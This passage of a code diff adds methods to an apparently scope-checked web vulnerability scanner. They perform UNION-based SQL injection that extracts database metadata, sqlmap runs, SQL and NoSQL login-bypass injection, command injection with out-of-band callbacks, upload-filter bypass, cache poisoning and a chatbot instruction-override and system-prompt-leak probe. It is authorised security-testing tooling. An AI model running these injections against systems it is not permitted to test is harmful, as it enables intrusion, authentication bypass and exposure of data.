+                            sqli.time_finding(url, p, item, ctl, slp, seconds), _req, None,
+                            timing=f"control={ctl:.1f}s vs injected-SLEEP({seconds}s)={slp:.1f}s"))
+                        ev.append(_req)
+                        break
+
+        if self.mission_id and ev:
+            await self._http(ev[0], "GET", capture=True)
+        # DB-METADATA ENRICHMENT: a CONFIRMED native SQLi gets read-only DB proof
+        # (version/current user/schema/database) attached — data-plane depth on the exact
+        # injectable endpoint, WITHOUT the deep planner-wide sqlmap fan-out. deep/insane only.
+        # Native UNION extraction first (deterministic, reliable); sqlmap as the fallback for
+        # non-UNION (boolean/time-based) injections. Both are strictly read-only.
+        if findings and getattr(self, "intensity", "standard") in ("deep", "insane"):
+            _tgt = findings[0].get("target") or url
+            proof, settings = await self._sqli_db_metadata(_tgt)
+            if not proof:
+                proof, settings = await self._sqlmap_enrich(_tgt)
+            if proof:
+                findings[0]["evidence"] = ((findings[0].get("evidence") or "")
+                                           + "\n\nDatabase access (read-only — no data dumped): " + proof).strip()
+                findings[0]["database_proof"] = proof
+                findings[0]["severity"] = "critical"          # data-plane access confirmed
+                findings[0]["settings"] = ((findings[0].get("settings") or "sqli oracle")
+                                           + " ; enrich: " + settings).strip(" ;")
+        return ToolResult("sqli", url, True,
+                          f"tested {len(params)} param(s), {len(findings)} confirmed SQLi", findings)
+
+    async def _sqlmap_enrich(self, url: str) -> tuple:
+        """Read-only DB-metadata extraction for a CONFIRMED SQLi: run sqlmap on the exact
+        injectable URL and pull whatever it proves — injection techniques, back-end DBMS
+        (confirmed or heuristic), banner, current user/db, database names. NEVER --dump
+        (no data theft). Attaches what actually landed, never fabricates. Returns
+        (proof_string, settings) or ('', '')."""
+        import re as _re
+        cmd = ["sqlmap", "-u", url, "--batch", "--flush-session", "--random-agent",
+               "--technique", "BEU", "--level", "3", "--risk", "2",
+               "--current-user", "--current-db", "--banner", "--dbs"]
+        _hdrs = self.session_headers or {}
+        _ck = _hdrs.get("Cookie") or _hdrs.get("cookie")
+        if _ck:
+            cmd += ["--cookie", _ck]
+        out, err = await self._cmd(cmd, timeout=420)
+        if err.startswith("__MISSING__") or (
+                "is vulnerable" not in out and "sqlmap identified" not in out and "the following injection" not in out):
+            return "", ""
+        proof = _parse_sqlmap_proof(out)                 # parameter, techniques, payloads, DBMS
+        parts = []
+        dbms = proof.get("dbms") or ""
+        if not dbms:
+            h = _re.search(r"back-end DBMS could be '([^']+)'", out)
+            if h:
+                dbms = h.group(1).strip() + " (heuristic)"
+        if dbms:
+            parts.append(f"DBMS={dbms}")
+        for lbl, key in (("banner", "banner"), ("current user", "current_user"),
+                         ("current database", "current_db")):
+            m = _re.search(lbl + r":\s*'([^'\n\r]+)'", out)
+            if m:
+                parts.append(f"{key}={m.group(1).strip()}")
+        mdb = _re.search(r"available databases \[\d+\]:\s*((?:\s*\[\*\][^\n]+\n?)+)", out)
+        if mdb:
+            names = [n.strip() for n in _re.findall(r"\[\*\]\s*([^\n\r]+)", mdb.group(1))]
+            if names:
+                parts.append("databases=" + ",".join(names[:8]))
+        if proof.get("types"):
+            parts.append("techniques=" + "; ".join(proof["types"][:4]))
+        settings = " ".join(cmd[3:])
+        if not parts:
+            return ("sqlmap independently confirmed the injection point (read-only)", settings)
+        return " | ".join(parts), settings
+
+    async def _sqli_db_metadata(self, url: str) -> tuple:
+        """Native UNION-based read-only DB-metadata extraction for a CONFIRMED SQLi.
+        Reflects DB version / current user / current schema / database through the
+        vulnerable UNION column and reads them back — SELECT-only, never touches user
+        tables, never writes. The marker is assembled by the DB from CHAR() codes (so it
+        is ABSENT from the request text), and a 2+2=4 sanity check proves the value came
+        from SQL EXECUTION, not input reflection. Deterministic and far more reliable
+        than a DBMS fingerprint. Returns (proof, settings) or ('', ''). Non-destructive."""
+        import httpx
+        from urllib.parse import parse_qsl
+        params = xt.params_of(url)
+        if not params:
+            return "", ""
+        qvals = dict(parse_qsl(urlparse(url).query, keep_blank_values=True))
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+
+        def _chars(tag):
+            return [f"CHAR({ord(ch)})" for ch in tag]
+
+        def marker(tag, mode):                        # DB-assembled token (not in the request text)
+            cc = _chars(tag)
+            return "||".join(cc) if mode == "pipe" else "CONCAT(" + ",".join(cc) + ")"
+
+        def concat3(a, mid, b, mode):
+            return f"{a}||{mid}||{b}" if mode == "pipe" else f"CONCAT({a},{mid},{b})"
+
+        def cast(fn, mode):
+            return f"CAST(({fn}) AS {'VARCHAR' if mode == 'pipe' else 'CHAR'})"
+
+        def unhtml(s):
+            return (s.replace("&apos;", "'").replace("&quot;", '"')
+                     .replace("&amp;", "&").replace("&#39;", "'"))
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=True,
+                                     headers=headers, timeout=25) as c:
+            async def q(p, payload):
+                t = xt.set_param(url, p, payload)
+                if not self.scope.validate(t)[0]:
+                    return 0, ""
+                try:
+                    r = await c.get(t)
+                    return r.status_code, r.text
+                except Exception:
+                    return 0, ""
+
+            for p in params[:3]:
+                orig = qvals.get(p, "1") or "1"
+                for mode in ("pipe", "concat"):        # || (H2/PG/Oracle/SQLite) then CONCAT() (MySQL)
+                    # ── column count: a well-formed UNION SELECT NULL×n stops erroring ──
+                    widths = []
+                    for n in range(1, 14):
+                        st, _ = await q(p, f"{orig}' UNION ALL SELECT {','.join(['NULL'] * n)}-- -")
+                        if st and st < 400:
+                            widths.append(n)
+                    # ── reflected column: CHAR-marker per position (numeric cols reject it) ──
+                    found = None
+                    for n in widths[:4]:
+                        for pos in range(n):
+                            tag = f"QZ{chr(65 + pos)}7"
+                            row = ["NULL"] * n
+                            row[pos] = marker(tag, mode)
+                            _, body = await q(p, f"{orig}' UNION ALL SELECT {','.join(row)}-- -")
+                            if body and tag in unhtml(body):
+                                found = (n, pos)
+                                break
+                        if found:
+                            break
+                    if not found:
+                        continue
+                    n, pos = found
+                    B = marker("QZX7", mode)           # boundary the DB assembles around each value
+
+                    async def extract(fn):
+                        row = ["NULL"] * n
+                        row[pos] = concat3(B, cast(fn, mode), B, mode)
+                        _, body = await q(p, f"{orig}' UNION ALL SELECT {','.join(row)}-- -")
+                        if not body:
+                            return None
+                        m = re.search(r"QZX7(.*?)QZX7", unhtml(body), re.S)
+                        v = m.group(1).strip() if m else None
+                        return v if (v and 0 < len(v) < 256 and v.upper() != "NULL") else None
+
+                    if await extract("2+2") != "4":     # DB isn't evaluating here -> wrong point/mode
+                        continue
+                    fields = (("version", ("H2VERSION()", "VERSION()", "version()", "@@VERSION")),
+                              ("current user", ("CURRENT_USER", "CURRENT_USER()", "USER()", "SYSTEM_USER", "USER")),
+                              ("current schema", ("SCHEMA()", "CURRENT_SCHEMA", "CURRENT_SCHEMA()")),
+                              ("database", ("DATABASE()", "CURRENT_CATALOG", "DB_NAME()")))
+                    parts = []
+                    for label, cands in fields:
+                        for fn in cands:
+                            v = await extract(fn)
+                            if v:
+                                parts.append(f"{label}={v}")
+                                break
+                    if parts:
+                        settings = (f"native UNION extraction via '{p}' "
+                                    f"({n} columns, reflected column {pos + 1}, {mode} concat)")
+                        return " | ".join(parts), settings
+        return "", ""
+
+    async def _run_auth_sqli(self, inp: dict) -> ToolResult:
+        """POST/JSON body auth-bypass SQLi on a login-style endpoint — the injection
+        class that query-string probes never reach (e.g. a JSON {email,password}
+        login). Baseline with a benign credential, then inject SQLi into each
+        credential field and confirm a real bypass (token/200 issued) or a SQL error.
+        Non-destructive: it only submits login attempts, never changes state."""
+        import json as _json
+        import sqli_tool as sqli
+        url = inp["url"]
+        fields = [f for f in (inp.get("fields") or []) if isinstance(f, str)]
+        cred_fields = [f for f in fields if any(h in f.lower() for h in sqli.LOGIN_FIELD_HINTS)] or ["email", "username"]
+        pw_field = next((f for f in fields if "pass" in f.lower()), "password")
+        headers = {"Content-Type": "application/json"}
+        findings, ev = [], []
+        for field in cred_fields[:2]:
+            benign = "bbh_" + os.urandom(4).hex() + "@test.invalid"
+            base_body = _json.dumps({field: benign, pw_field: "bbh_" + os.urandom(3).hex()})
+            rb = await self._http(url, "POST", headers, base_body, capture=False)
+            if rb.get("error") or not rb.get("status"):
+                continue
+            for payload in sqli.AUTH_BYPASS_PAYLOADS:
+                inj_body = _json.dumps({field: payload, pw_field: "x"})
+                ri = await self._http(url, "POST", headers, inj_body, capture=False)
+                if ri.get("error"):
+                    continue
+                hits = sqli.error_signatures(rb.get("body", ""), ri.get("body", ""))
+                if hits:
+                    f = self._attach_poc(sqli.error_finding(url, field, payload, hits),
+                                         url, ri, method="POST", body=inj_body)
+                    await self._http(url, "POST", headers, inj_body, capture=True)
+                    findings.append(f); ev.append(inj_body); break
+                conf = sqli.auth_bypass_confirmed(rb.get("status", 0), rb.get("body", ""),
+                                                  ri.get("status", 0), ri.get("body", ""))
+                if conf:
+                    findings.append(self._attach_poc(
+                        sqli.auth_bypass_finding(url, field, payload, conf["signal"]),
+                        url, ri, method="POST", body=inj_body))
+                    await self._http(url, "POST", headers, inj_body, capture=True)
+                    ev.append(inj_body); break
+            if findings:
+                break
+        summary = ("auth-bypass SQLi CONFIRMED on the login body" if findings
+                   else "no body auth-bypass SQLi on this endpoint")
+        return ToolResult("auth_sqli", url, True, summary, findings)
+
+    async def _run_nosqli(self, inp: dict) -> ToolResult:
+        """NoSQL (MongoDB-style) operator injection on a parameterized URL. Appends
+        an operator suffix to the param NAME (id[$ne]=..., id[$regex]=...) and
+        compares against a plain non-matching-value control — an operator that
+        broadens the match back to baseline-shaped output, while the control does
+        not, confirms the parameter reaches a NoSQL query unsanitised. Also checks
+        for a driver error signature. Read-only payloads."""
+        import httpx
+        import nosqli_tool as ns
+        url = inp["url"]
+        # bounded to 4 params — each param costs up to ~7 remote round-trips across
+        # the error + boolean stages, and this runs alongside sqli/cmdi/xss/etc. on
+        # the same endpoint, so keeping this tight matters for scan wall-clock time.
+        params = (inp.get("params") or xt.params_of(url))[:self._ni(4, 8, 16)]
+        if not params:
+            return ToolResult("nosqli", url, True, "No query parameters to test", [])
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, ev = [], []
+
+        async def get(c, target):
+            if not self.scope.validate(target)[0]:
+                return None
+            try:
+                return await c.get(target)
+            except Exception:
+                return None
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers, timeout=15) as c:
+            base_r = await get(c, url)
+            base_body = base_r.text if base_r is not None else ""
+            for p in params:
+                confirmed = False
+                # 1) error-based: an operator payload that a naive concatenation breaks.
+                # set_operator_param REMOVES the original p=... pair and adds p[$op]=...
+                # — xt.set_param cannot inject a new key, only replace an existing one,
+                # so using it here would silently no-op and re-request the baseline.
+                for suffix in ns.OPERATOR_SUFFIXES:
+                    probe_url = ns.set_operator_param(url, p, suffix, "bbh_nosqli_probe")
+                    r = await get(c, probe_url)
+                    if r is None:
+                        continue
+                    hits = ns.error_signatures(base_body, r.text)
+                    if hits:
+                        findings.append(self._attach_poc(ns.error_finding(url, p, suffix, hits), probe_url, r))
+                        ev.append(probe_url); confirmed = True
+                        break
+                if confirmed:
+                    continue
+                # 2) boolean-based: operator broadens the match vs a plain non-matching
+                # value control on the SAME (non-operator) param name. The "missing
+                # param" false-positive baseline is fetched LAZILY, only when we
+                # actually reach this stage (skipped whenever error-based confirms).
+                miss_r = await get(c, ns.missing_param_url(url, p))
+                miss_body = miss_r.text if miss_r is not None else None
+                ctl_url = xt.set_param(url, p, "bbh_nosqli_" + os.urandom(3).hex())
+                ctl_r = await get(c, ctl_url)
+                ctl_body = ctl_r.text if ctl_r is not None else ""
+                for pair in ns.boolean_probe_pairs(p):
+                    op_url = ns.set_operator_param(url, p, pair["suffix"], pair["value"])
+                    op_r = await get(c, op_url)
+                    if op_r is None:
+                        continue
+                    if ns.analyze_boolean(base_body, op_r.text, ctl_body, miss_body):
+                        findings.append(self._attach_poc(
+                            ns.boolean_finding(url, p, pair["ctx"]), op_url, op_r,
+                            timing=f"operator payload broadened the match vs control ({ctl_url})"))
+                        ev.append(op_url); confirmed = True
+                        break
+                if confirmed:
+                    continue
+
+        if self.mission_id and ev:
+            await self._http(ev[0], "GET", capture=True)
+        return ToolResult("nosqli", url, True,
+                          f"tested {len(params)} param(s), {len(findings)} confirmed NoSQL injection", findings)
+
+    async def _run_form_nosqli(self, inp: dict) -> ToolResult:
+        """POST/JSON body NoSQL auth-bypass on a login-style endpoint — the canonical
+        MongoDB login bypass ({"$ne": null} in place of a credential string), the
+        class query-string probes never reach. Baselines with a benign credential,
+        injects operator objects into each credential field, confirms a real bypass
+        (token/200 issued). Non-destructive: only submits login attempts."""
+        import json as _json
+        import nosqli_tool as ns
+        url = inp["url"]
+        fields = [f for f in (inp.get("fields") or []) if isinstance(f, str)]
+        cred_fields = [f for f in fields if any(h in f.lower() for h in ns.LOGIN_FIELD_HINTS)] or ["email", "username"]
+        pw_field = next((f for f in fields if "pass" in f.lower()), "password")
+        headers = {"Content-Type": "application/json"}
+        findings = []
+        for field in cred_fields[:2]:
+            benign = "bbh_" + os.urandom(4).hex() + "@test.invalid"
+            base_body = _json.dumps({field: benign, pw_field: "bbh_" + os.urandom(3).hex()})
+            rb = await self._http(url, "POST", headers, base_body, capture=False)
+            if rb.get("error") or not rb.get("status"):
+                continue
+            for operator in ns.AUTH_BYPASS_OPERATORS:
+                inj_body = _json.dumps({field: operator, pw_field: operator})
+                ri = await self._http(url, "POST", headers, inj_body, capture=False)
+                if ri.get("error"):
+                    continue
+                conf = ns.auth_bypass_confirmed(rb.get("status", 0), rb.get("body", ""),
+                                                ri.get("status", 0), ri.get("body", ""))
+                if conf:
+                    findings.append(ns.auth_bypass_finding(url, field, operator, conf["signal"]))
+                    await self._http(url, "POST", headers, inj_body, capture=True)
+                    break
+            if findings:
+                break
+        summary = ("auth-bypass NoSQLi CONFIRMED on the login body" if findings
+                   else "no body auth-bypass NoSQLi on this endpoint")
+        return ToolResult("form_nosqli", url, True, summary, findings)
+
+    async def _run_cmdi(self, inp: dict) -> ToolResult:
+        import time
+        import httpx
+        import collaborator as collab
+        import cmdi_tool as cmdi
+        from urllib.parse import parse_qsl
+        url = inp["url"]
+        params = (inp.get("params") or xt.params_of(url))[:self._ni(8, 16, 32)]
+        if not params:
+            return ToolResult("cmdi", url, True, "No query parameters to test", [])
+        seconds = max(3, min(int(inp.get("delay", 5)), 15))
+        qvals = dict(parse_qsl(urlparse(url).query, keep_blank_values=True))
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, ev = [], []
+
+        async def get(c, target):
+            if not self.scope.validate(target)[0]:
+                return None, 0.0
+            t0 = time.perf_counter()
+            try:
+                r = await c.get(target)
+                return r, time.perf_counter() - t0
+            except Exception:
+                return None, time.perf_counter() - t0
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers,
+                                     timeout=seconds + 20) as c:
+            base_r, _ = await get(c, url)
+            base_body = base_r.text if base_r is not None else ""
+            for p in params:
+                orig = qvals.get(p, "1")
+                confirmed = False
+                # 1) computed-output
+                for item in cmdi.output_payloads(orig):
+                    r, _ = await get(c, xt.set_param(url, p, item["payload"]))
+                    if r is None:
+                        continue
+                    hit = cmdi.analyze_output(base_body, r.text)
+                    if hit:
+                        _req = xt.set_param(url, p, item["payload"])
+                        findings.append(self._attach_poc(cmdi.output_finding(url, p, item["payload"], hit), _req, r))
+                        ev.append(_req); confirmed = True
+                        break
+                if confirmed:
+                    continue
+                # 2) time-based blind
+                for item in cmdi.time_payloads(orig, seconds):
+                    _, ctl = await get(c, xt.set_param(url, p, item["control"]))
+                    _, slp = await get(c, xt.set_param(url, p, item["payload"]))
+                    if cmdi.analyze_time(ctl, slp, seconds):
+                        _req = xt.set_param(url, p, item["payload"])
+                        findings.append(self._attach_poc(
+                            cmdi.time_finding(url, p, item, ctl, slp, seconds), _req, None,
+                            timing=f"control={ctl:.1f}s vs injected-sleep({seconds}s)={slp:.1f}s"))
+                        ev.append(_req); confirmed = True
+                        break
+                if confirmed or not collab.enabled():
+                    continue
+                # 3) OOB (blind, via the native collaborator)
+                token = collab.new_token(); collab.register(token)
+                purl = collab.probe_url(token)
+                for payload in cmdi.oob_payloads(orig, purl):
+                    await get(c, xt.set_param(url, p, payload))
+                inter = []
+                for _ in range(6):
+                    inter = collab.hits(token)
+                    if inter:
+                        break
+                    await asyncio.sleep(0.5)
+                if inter:
+                    findings.append(self._attach_poc(
+                        cmdi.oob_finding(url, p, purl, inter), xt.set_param(url, p, payload), None,
+                        timing=f"out-of-band callback to {purl} fired from the target ({len(inter)} interaction(s))"))
+                collab.clear(token)
+
+        if self.mission_id and ev:
+            await self._http(ev[0], "GET", capture=True)
+        return ToolResult("cmdi", url, True,
+                          f"tested {len(params)} param(s), {len(findings)} confirmed command injection", findings)
+
+    async def _run_form_cmdi(self, inp: dict) -> ToolResult:
+        """POST/form-body OS command injection on a captured HTML form — the body-
+        parameter class query-string cmdi never reaches (e.g. a DVWA-style exec form
+        POSTing `ip`). Baselines the form, injects computed-output + time payloads into
+        each field, and reuses the cmdi oracles (an echoed payload cannot false-positive)."""
+        import time
+        import cmdi_tool as cmdi
+        import csrf_tool as csrf
+        from urllib.parse import urlencode
+        url = inp["url"]
+        _SKIP = {"submit", "btn", "button", "send", "login", "user_token", "csrf",
+                 "csrf_token", "_token", "authenticity_token"}
+        headers = {"Content-Type": "application/x-www-form-urlencoded"}
+        # Forms to test: caller-supplied fields (a pre-captured form) OR self-discover
+        # by fetching the page and parsing its forms — so this works whether or not the
+        # form was captured earlier.
+        forms = []
+        if inp.get("fields"):
+            forms.append((url, [f for f in inp["fields"] if isinstance(f, str) and f]))
+        else:
+            r0 = await self._http(url, "GET", capture=False)
+            if not r0.get("error"):
+                for fm in csrf.parse_forms(r0.get("body", ""), r0.get("final_url") or url):
+                    if (fm.get("method") or "").upper() == "POST" or fm.get("inputs"):
+                        forms.append((fm.get("action") or url, fm.get("inputs", [])))
+        findings = []
+        for action, all_fields in forms:
+            if not self.scope.validate(action)[0]:
+                continue
+            fields = [f for f in all_fields if f and f.lower() not in _SKIP]
+            if not fields:
+                continue
+
+            def body(field, val):
+                return urlencode({k: (val if k == field else "1") for k in all_fields})
+
+            rb = await self._http(action, "POST", headers, body(fields[0], "127.0.0.1"), capture=False)
+            base_body = rb.get("body", "")
+            done = False
+            # Output oracle only (fast, no sleeps). This runs across many self-fetched
+            # pages, so the 5s time-based oracle would make a remote scan crawl; the
+            # computed-output oracle (an echoed payload cannot false-positive) catches
+            # the common reflected case. Blind form cmdi stays the query-param tool's job.
+            for field in fields[:6]:
+                for item in cmdi.output_payloads("127.0.0.1"):
+                    r = await self._http(action, "POST", headers, body(field, item["payload"]), capture=False)
+                    if r.get("error"):
+                        continue
+                    hit = cmdi.analyze_output(base_body, r.get("body", ""))
+                    if hit:
+                        f = cmdi.output_finding(action, field, item["payload"], hit); f["target"] = action
+                        await self._http(action, "POST", headers, body(field, item["payload"]), capture=True)
+                        findings.append(f); done = True; break
+                if done:
+                    break
+        summary = (f"command injection CONFIRMED in the form body ({findings[0]['target']})" if findings
+                   else "no body command injection in the page's forms")
+        return ToolResult("form_cmdi", url, True, summary, findings)
+
+    async def _run_upload_test(self, inp: dict) -> ToolResult:
+        """File-upload extension-filter bypass test (CWE-434). Non-destructive: every
+        payload is a small inert canary, never functional shell code. Sends a
+        plainly-blocked control (.exe) first — if it is rejected (proving a filter
+        exists), tries a bounded set of disguised-extension bypass filenames
+        (double extension, case variation, semicolon) with an image magic-byte
+        prefix. CONFIRMED only when the control was rejected AND a bypass variant
+        was accepted; if the control itself is accepted, that is a separate
+        no-filter-observed lead, never invented as a confirmed bypass."""
+        import os as _os
+        import upload_tool as up
+        url = inp["url"]
+        file_field = inp.get("field")
+        other_fields = inp.get("other_fields") or []
+        action = inp.get("action") or url
+        if not file_field:
+            r0 = await self._http(url, "GET", capture=False)
+            if r0.get("error"):
+                return ToolResult("upload_test", url, True, "Could not fetch page for form discovery", [])
+            forms = up.find_upload_forms(r0.get("body", ""), r0.get("final_url") or url)
+            if not forms:
+                return ToolResult("upload_test", url, True, "No file-upload form found", [])
+            fm = forms[0]
+            action, file_field, other_fields = fm["action"], fm["file_field"], fm["other_fields"]
+        if not self.scope.validate(action)[0]:
+            return ToolResult("upload_test", url, False, "", [], f"SCOPE BLOCK: {action} not in scope")
+
+        token = _os.urandom(4).hex()
+        canary = up.CANARY_BODY_TPL.format(token=token)
+
+        # 1) control: a plainly-blocked extension, benign content
+        ch, cb = up.multipart_body(file_field, f"apolaki_control_{token}.{up.BLOCKED_CONTROL_EXT}",
+                                   canary, other_fields, content_type="application/octet-stream")
+        cr = await self._http(action, "POST", ch, cb, capture=False)
+        control_verdict = up.verdict(0, "", cr.get("status", 0), cr.get("body", ""))
+
+        findings = []
+        if control_verdict == "accepted":
+            # nothing to bypass — no filter was observed at all
+            findings.append(up.no_restriction_lead(file_field))
+        else:
+            for filename, ext in up.bypass_filenames("apolaki_" + token):
+                bh, bb = up.multipart_body(file_field, filename, "GIF89a " + canary, other_fields,
+                                           content_type="image/gif")
+                br = await self._http(action, "POST", bh, bb, capture=False)
+                v = up.verdict(cr.get("status", 0), cr.get("body", ""), br.get("status", 0), br.get("body", ""))
+                if v == "accepted":
+                    upload_url = up.extract_url(br.get("body", ""))
+                    findings.append(up.bypass_finding(file_field, filename, ext, upload_url))
+                    await self._http(action, "POST", bh, bb, capture=True)
+                    break
+        summary = (f"upload filter BYPASSED ({findings[0]['title'][:50]})" if findings and findings[0]["severity"] == "critical"
+                   else ("no restriction observed on upload endpoint" if findings else "upload filter held; no bypass"))
+        return ToolResult("upload_test", action, True, summary, findings)
+
+    async def _run_cache_poison(self, inp: dict) -> ToolResult:
+        """Web cache-poisoning / unkeyed-header test (CWE-444-adjacent). Owns its own
+        cache entry via a per-run cache-buster query param — never touches a real
+        visitor's cached response. Single-shot: stops at the first CONFIRMED header
+        and never repeats poisoning against the same endpoint. CONFIRMED only when a
+        SUBSEQUENT unpoisoned request to the same cache-buster URL still receives the
+        injected canary — proof the cache actually stored and served it."""
+        import os as _os
+        import cache_tool as ct
+        url = inp["url"].rstrip("/") or inp["url"]
+        sep = "&" if "?" in url else "?"
+        cb = _os.urandom(4).hex()
+        target = f"{url}{sep}bbh_cb={cb}"
+        headers_to_try = [h for h in ct.POISON_HEADERS if h.lower() not in
+                          {k.lower() for k in (self.session_headers or {})}][:len(ct.POISON_HEADERS)]
+        findings = []
+        for header in headers_to_try:
+            canary = ct.canary_value(_os.urandom(3).hex())
+            poisoned = await self._http(target, "GET", {header: canary}, capture=False)
+            if poisoned.get("error"):
+                continue
+            if not ct.reflects(canary, poisoned.get("body", ""), poisoned.get("headers", {})):
+                continue
+            if not ct.is_cacheable(poisoned.get("headers", {})):
+                findings.append(ct.unkeyed_header_lead(target, header, canary))
+                break
+            # confirmatory re-request: SAME cache-buster URL, NO poison header
+            clean = await self._http(target, "GET", {}, capture=False)
+            if not clean.get("error") and ct.reflects(canary, clean.get("body", ""), clean.get("headers", {})):
+                findings.append(ct.poison_confirmed_finding(target, header, canary))
+                await self._http(target, "GET", {header: canary}, capture=True)
+                break
+            findings.append(ct.unkeyed_header_lead(target, header, canary))
+            break
+        summary = (f"cache poisoning CONFIRMED via {findings[0]['tags'][1]}" if findings and findings[0]["confidence"] == "confirmed"
+                   else ("unkeyed header reflected (unconfirmed persistence)" if findings else "no unkeyed-header reflection observed"))
+        return ToolResult("cache_poison", target, True, summary, findings)
+
+    async def _run_llm_probe(self, inp: dict) -> ToolResult:
+        """LLM/chatbot prompt-injection probe (CWE-1427 / OWASP LLM01). Only fires
+        against a URL that already looks like a chat/AI endpoint — never spams every
+        endpoint. Sends a benign instruction-override probe asking the model to
+        emit a unique marker; CONFIRMED only on exact marker compliance (a marker
+        has zero legitimate reason to appear in any real response). A separate
+        system-prompt-leak probe is heuristic-only and always stays a lead."""
+        import json as _json
+        import os as _os
+        import llm_tool as lt
+        url = inp["url"]
+        if not lt.looks_like_chat_endpoint(url):
+            return ToolResult("llm_probe", url, True, "URL does not look like a chat/AI endpoint — skipped", [])
+        token = _os.urandom(4).hex()
+        headers = {"Content-Type": "application/json"}
+        field_candidates = inp.get("field_candidates") or ["message", "prompt", "query", "text", "input"]
+        findings = []
+        canary_text = lt.canary_probe(token)
+        for field in field_candidates:
+            body = _json.dumps({field: canary_text})
+            r = await self._http(url, "POST", headers, body, capture=False)
+            if r.get("error"):
+                continue
+            if lt.canary_confirmed(r.get("body", ""), token):
+                findings.append(lt.injection_confirmed_finding(url, token, r.get("body", "")))
+                await self._http(url, "POST", headers, body, capture=True)
+                break
+        if not findings and field_candidates:
+            body = _json.dumps({field_candidates[0]: lt.system_prompt_probe()})
+            r = await self._http(url, "POST", headers, body, capture=False)
+            if not r.get("error") and lt.looks_like_system_leak(r.get("body", "")):
+                findings.append(lt.system_leak_lead(url, r.get("body", "")))
+        summary = ("prompt injection CONFIRMED (instruction override)" if findings and findings[0]["confidence"] == "confirmed"
+                   else ("possible system-prompt disclosure (lead)" if findings else "no prompt-injection signal observed"))
+        return ToolResult("llm_probe", url, True, summary, findings)
+
+    async def _run_zap(self, inp: dict) -> ToolResult:
+        import zap_client as zc
+        url = inp["url"]
+        if not zc.configured():
+            return ToolResult("zap", url, True,
+                              "ZAP not configured — enable with: docker compose --profile zap up -d "
+                              "and set ZAP_ADDR=http://zap:8090", [])
+        # 120s per-call timeout: under a heavy thorough/demon scan the ZAP API (esp.
+        # /alerts and status polls) is slow; the 30s default read-timed-out and, since
+        # httpx ReadTimeout stringifies to '', surfaced as a blank "ZAP scan error:".
+        zap = zc.ZapClient(timeout=120)
+        try:
+            await zap.version()
+        except Exception as e:
+            return ToolResult("zap", url, False, "", [], f"ZAP daemon unreachable at ZAP_ADDR: {e}")
+
+        # DEF-2 guard: clear any orphaned scans from an earlier/killed mission so this
+        # run starts against a fresh, responsive daemon (a still-running prior scan
+        # otherwise overloads the shared ZAP and its API read-times-out).
+        await zap.stop_all()
+        name = f"bbh-{self.mission_id or 'x'}-{os.urandom(2).hex()}"
+        try:
+            ctx_id = await zap.new_context(name)
+            for rx in zc.include_regexes(self.scope):
+                await zap.include_in_context(name, rx)
+            # seed the context: start URL + discovered in-scope URLs on the same host
+            await zap.access_url(url)
+            base = urlparse(url)
+            for s in [u for u in self.urls if urlparse(u).netloc == base.netloc][:40]:
+                try:
+                    await zap.access_url(s)
+                except Exception:
+                    pass
+            # policy: passive (spider + passive scan, NO active scan) | safe_active
+            # (rate-limited active scan) | thorough_active (deeper active scan).
+            policy = (inp.get("policy") or getattr(self, "zap_policy", "safe_active"))
+            if policy not in ("passive", "safe_active", "thorough_active"):
+                policy = "safe_active"
+            ascan_err = ""      # set if the active scan degrades but passive alerts survive
+            # spider -> ajax spider (SPA) — always run (feeds the passive scanner too)
+            sid = await zap.spider(url, context=name)
+            if sid is not None:
+                await zap.wait_int(lambda: zap.spider_status(sid),
+                                   cap=int(inp.get("spider_seconds", 180)), stop_event=self.stop_event)
+            try:
+                await zap.ajax_start(url, context=name)
+                await zap.wait_str(lambda: zap.ajax_status(), cap=120, stop_event=self.stop_event)
+            except Exception:
+                pass
+            if policy == "passive":
+                # passive scanning runs automatically as ZAP processes the crawled
+                # traffic; drain its queue (remaining==0 -> "100% done"), then
+                # collect alerts. No active scan.
+                async def _pscan_done():
+                    return 100 if (await zap.pscan_remaining()) == 0 else 0
+                await zap.wait_int(_pscan_done, cap=90, stop_event=self.stop_event)
+            else:
+                # active scan — two INDEPENDENT dials:
+                #  SPEED = request pacing (delay + threads + parallel hosts): turtle
+                #    is slow/polite for fragile/production targets; fast maximises
+                #    throughput. This is about network manners, not attack depth.
+                #  AGGRESSION = ZAP attack strength per parameter: low is gentle,
+                #    demon throws every payload (HIGH strength) and flags anything
+                #    (LOW alert threshold). This is about how HARD it attacks, not
+                #    how fast. e.g. turtle+demon = slow on the wire, brutal per param.
+                speed = (inp.get("speed") or getattr(self, "zap_speed", "normal"))
+                aggr = (inp.get("aggression") or getattr(self, "zap_aggression", "normal"))
+                _SPEED = {"turtle": (1200, 1, 1, 900), "normal": (200, 2, 2, None),
+                          "fast": (0, 6, 6, 900)}
+                _AGGR = {"low": ("LOW", "HIGH"), "normal": ("MEDIUM", None),
+                         "demon": ("HIGH", "LOW")}
+                delay_ms, threads, hosts, cap_override = _SPEED.get(speed, _SPEED["normal"])
+                strength, threshold = _AGGR.get(aggr, _AGGR["normal"])
+                setups = [zap.add_scan_header(), zap.set_injectable(),
+                          zap.set_scan_rate(delay_ms=delay_ms, threads_per_host=threads),
+                          zap.set_hosts_per_scan(hosts),
+                          zap.set_attack_strength(strength, threshold)]
+                oast = inp.get("oast_service") or os.getenv("ZAP_OAST_SERVICE", "")
+                if oast:
+                    setups.append(zap.set_oast_service(oast))
+                for setup in setups:
+                    try:
+                        await setup
+                    except Exception:
+                        pass
+                # Active scan in its OWN try: if it errors or times out (common with
+                # thorough_active on a slow live target), keep the passive alerts already
+                # gathered rather than discarding the whole ZAP result.
+                try:
+                    asid = await zap.ascan(url, context_id=ctx_id, policy=inp.get("scan_policy") or None)
+                    if asid is not None:
+                        cap = int(inp.get("scan_seconds", cap_override or (300 if policy == "safe_active" else 600)))
+                        await zap.wait_int(lambda: zap.ascan_status(asid), cap=cap, stop_event=self.stop_event)
+                except Exception as _ae:
+                    ascan_err = f"{type(_ae).__name__}: {_ae}".strip(": ")
+            raw = zc.dedup_alerts(await zap.alerts(baseurl=f"{base.scheme}://{base.netloc}"))
+        except Exception as e:
+            return ToolResult("zap", url, False, "", [], f"ZAP scan error: {type(e).__name__}: {e}".strip(": "))
+
+        findings = [zc.alert_to_finding(a) for a in raw]
